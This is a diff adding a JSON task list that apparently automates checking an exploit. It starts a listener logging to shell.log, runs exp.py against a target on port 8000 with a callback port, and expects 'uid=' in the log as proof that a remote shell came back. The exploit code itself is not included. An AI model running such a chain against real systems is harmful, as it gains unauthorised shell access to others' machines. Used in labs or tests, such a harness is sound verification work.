@@ -1,0 +1,33 @@
+{
+  "tasks": [
+    {
+      "id": "cleanup listener",
+      "command": "pkill -f listener.py || true"
+    },
+    {
+      "id": "start listener",
+      "command": "python3 listener.py > shell.log 2>&1 &"
+    },
+    {
+      "id": "wait listener",
+      "command": "sleep 10"
+    },
+    {
+      "id": "run exploit",
+      "command": "python3 exp.py --target http://{ip}:8000/ --callback-port 80"
+    },
+    {
+      "id": "wait shell output",
+      "command": "sleep 10"
+    },
+    {
+      "id": "show shell output",
+      "command": "cat shell.log",
+      "expect": "uid="
+    },
+    {
+      "id": "cleanup",
+      "command": "pkill -f listener.py || true"
+    }
+  ]
+}
